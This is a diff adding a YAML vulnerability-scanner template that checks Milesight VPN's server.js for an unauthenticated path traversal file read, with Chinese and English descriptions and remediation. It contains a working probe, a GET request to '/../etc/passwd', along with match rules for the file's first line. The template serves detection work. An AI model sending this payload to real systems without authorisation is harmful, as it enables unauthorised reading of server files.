@@ -1,0 +1,71 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-txt-milesight-vpn-serverjs-fileread
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/../etc/passwd'
+    Headers: 'Accept: */*'
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 借助 Node 路由对 ../ 的拼接缺陷读取系统口令文件
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      root:x:0:0:
+      root::0:0:
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: Milesight VPN
+Lang:
+  - javascript
+Tags:
+  - fileread
+  - unauth
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Milesight VPN server.js 任意文件读取漏洞
+    Description: |
+      Milesight VPN 的 server.js（Node.js）Web 服务在处理请求路径时未对 ../ 做归一化/过滤，
+      直接把 URL 路径拼接到文件读取逻辑中，未授权攻击者可通过 /../etc/passwd 形式的路径
+      （请求行开头的 ../ 由 Node http 模块原样传给应用层，绕过浏览器/中间件的常规归一化）
+      读取服务器任意文件。
+      判定依据：响应体中包含 /etc/passwd 的固定首行 root:x:0:0:（或 root::0:0:），
+      这是口令文件必然出现的内容，正常页面不会包含，误报率低。
+      已知边界：仅验证类 Unix 系统；Windows 目标需改用其它文件路径本模板不覆盖。
+    Solution: |
+      升级 Milesight VPN 至官方修复版本；在 server.js 路由层对路径做
+      path.normalize 并拒绝包含 ../ 的请求；限制 Web 进程文件读取权限。
+  en:
+    Name: Milesight VPN server.js Arbitrary File Read
+    Description: |
+      The server.js (Node.js) web service of Milesight VPN concatenates the URL path into
+      file access without filtering ../, allowing an unauthenticated attacker to read
+      arbitrary files via a path like /../etc/passwd (the leading ../ is passed verbatim by
+      the HTTP layer, bypassing common normalization).
+      Detection: the response body contains the fixed first line of /etc/passwd
+      (root:x:0:0: or root::0:0:), which is always present in that file and absent from
+      normal pages, so false positives are minimal.
+      Known limits: Unix-like targets only; Windows targets are out of scope.
+    Solution: |
+      Upgrade Milesight VPN to the fixed release; normalize request paths and reject ../;
+      restrict file read permissions of the web process.
